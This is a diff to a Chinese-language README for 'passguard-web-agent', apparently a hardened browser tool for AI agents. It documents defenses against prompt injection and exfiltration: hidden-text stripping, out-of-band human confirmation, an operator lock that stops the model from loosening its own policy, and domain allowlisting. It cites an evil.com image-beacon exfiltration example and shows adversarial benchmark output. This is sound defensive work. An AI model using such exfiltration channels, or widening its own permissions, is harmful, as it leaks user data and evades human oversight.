@@ -31,12 +31,16 @@ npx skills add haoranyoung09-sys/passguard-web-agent
 ```
 
 ### 方式 B：作为 MCP Server 使用（Claude Desktop / Cursor / Antigravity）
-将以下配置加入你的 MCP 配置文件（`mcpServers`）：
+将以下配置加入你的 MCP 配置文件（`mcpServers`）。推荐传入 `--lock-contract` 启用 **Operator-Locked（操作者锁定）模式**，彻底隐藏策略覆写参数，防止模型自行放宽域名或关闭写确认：
 ```json
 {
   "passguard-web-agent": {
     "command": "python",
-    "args": ["/path/to/passguard-web-agent/scripts/mcp_server.py"]
+    "args": [
+      "/path/to/passguard-web-agent/scripts/mcp_server.py",
+      "--lock-contract",
+      "/path/to/passguard-web-agent/contracts/readonly-research.yaml"
+    ]
   }
 }
 ```
@@ -48,16 +52,16 @@ npx skills add haoranyoung09-sys/passguard-web-agent
 1. **单线程 Playwright Actor 执行模型（`scripts/safe_browser.py`）**
    - 所有 Playwright 生命周期与页面操作均通过任务队列串行调度到同一条专用工作线程执行，彻底避免 `ThreadingHTTPServer` 多线程并发引发的 greenlet 跨线程报错。
 2. **带外（OOB）原生人工确认（`scripts/oob_confirm.py`）**
-   - 代码中**不存在** `--confirm-risk` 这类可供模型自行传递的绕过参数。高危点击、写请求与跨站敏感数据填充会直接弹出置顶的系统原生 `tkinter` 确认框，独立于网页 DOM 和 LLM CLI 通道之外；无图形界面时默认 Fail-Closed（拒绝）。
-3. **全资源类型域名白名单 & 禁用 Service Worker**
+   - 代码中**不存在** `--confirm-risk` 这类可供模型自行传递的绕过参数。高危点击、写请求与跨站敏感数据填充会拉起独立的短生命周期子进程弹出系统原生 `tkinter` 确认框（在 Windows / macOS / Linux 均严格运行于主线程），并对网页来源标签做换行符与控制字符清洗以防内容伪造；无图形界面时默认 Fail-Closed（拒绝）。
+3. **全资源类型域名白名单、严格收敛 & 禁用 Service Worker**
    - 启动 Chromium 时强制设置 `service_workers="block"`。
-   - `--allow-domains` 拦截范围覆盖**全部资源类型**（页面文档、XHR/fetch、图片、脚本、`ping`/`sendBeacon` 与 WebSocket），封堵 `<img src="evil.com/?d=...">` 与信标外泄通道（静态 CDN 可通过 `asset_domains` 单独放行）。
+   - `--allow-domains` 拦截范围覆盖**全部资源类型**（页面文档、XHR/fetch、图片、脚本、`ping`/`sendBeacon` 与 WebSocket），封堵 `<img src="evil.com/?d=...">` 与信标外泄通道。命令行参数只能进一步**收紧**契约，严禁拓宽域名、延长 TTL 或关闭写确认。
 4. **按“实际效果”拦截写请求 + 智能模式**
    - 在 `_route_guard` 中拦截所有 `POST`、`PUT`、`PATCH`、`DELETE`、`ping` 与 WebSocket 请求，先将 JSON/表单请求体整理为可读字段摘要并脱敏，经人工批准后才放行。
    - 支持 `confirm_writes_mode`：`strict`（全部写入弹窗确认）、`smart`（自动放行 `rules.yaml` 中配置的良性遥测接口，但仍受写入配额限制）或 `none`。
-5. **TOCTOU 点击实时复核 & 多 Frame / Shadow DOM 快照**
+5. **TOCTOU 点击实时复核、多标签页 & 开放 Shadow DOM 穿透**
    - 页面导航后自动清空旧的 `@eN` 引用；每次点击前会再次实时读取 DOM 元素的 `innerText`、`aria-label`、`title` 与 `type` 复核高危关键词。
-   - 遍历 `page.frames` 与开放 `shadowRoot`，并沿祖先节点计算真实背景色，过滤 `display:none`、`visibility:hidden`、极低透明度、极小字号（`<2px`）、屏幕外及与背景同色的隐藏文本。
+   - 遍历 `page.frames` 与开放 `shadowRoot` 并生成可穿透选择器（开放 Shadow DOM 元素既可见也可点击），通过 `context.on("page")` 自动追踪新标签页（`tabs`、`switch-tab`），并补齐 `back`、`scroll`、`press`、`select`、`wait` 常用交互命令。
 6. **零凭证密码框熔断器**
    - `input[type="password"]` 及 `autocomplete="*password*"` 元素会从快照中剔除，并在 `fill` 时通过实时 DOM 校验拒绝填充。遇到登录 URL（路径段边界匹配）或 OTP/扫码/Passkey 页面时返回退出码 `3`（`LOGIN_REQUIRED`），暂停交由用户在可见浏览器窗口手动登录。
 7. **跨站污点追踪（防数据外泄）**
@@ -93,20 +97,23 @@ npx skills add haoranyoung09-sys/passguard-web-agent
 ## 运行单元测试与对抗靶场
 
 ```bash
-# 纯 Python 单元测试（13 项检查，无需启动浏览器）
+# 纯 Python 单元测试（15 项检查，无需启动浏览器）
 python -m unittest discover -s tests -v
 
-# 真实 Chromium 端到端对抗基准测试（6 项检查，需先安装 Playwright + Chromium）
+# 真实 Chromium 端到端对抗基准测试（9 项检查，需先安装 Playwright + Chromium）
 python bench/run_bench.py
 ```
 
-最近一次实测 `PassGuard Bench` 输出：
+最近一次实测 `PassGuard Bench v2` 输出：
 ```text
-[1/6] Starting BrowserController...
-[2/6] Navigating to adversarial fixture...
-[3/6] Checking hidden-text injection stripping...
-[4/6] Taking snapshot & testing deceptive POST /api/pay...
-[5/6] Testing sendBeacon block & password circuit breaker...
-[6/6] Closing controller & verifying ephemeral cleanup...
-PassGuard Bench: ALL 6 E2E ADVERSARIAL CHECKS PASSED.
+[1/9] Starting BrowserController...
+[2/9] Navigating & checking hidden-text injection stripping...
+[3/9] Taking snapshot & testing deceptive POST /api/pay...
+[4/9] Testing sendBeacon block...
+[5/9] Testing TOCTOU live-DOM mutation defense...
+[6/9] Testing open Shadow DOM piercing click...
+[7/9] Testing select, scroll, press & multi-tab switching...
+[8/9] Testing password-field login circuit breaker...
+[9/9] Closing controller & verifying ephemeral cleanup...
+PassGuard Bench v2: ALL 9 E2E ADVERSARIAL & INTERACTION CHECKS PASSED.
 ```
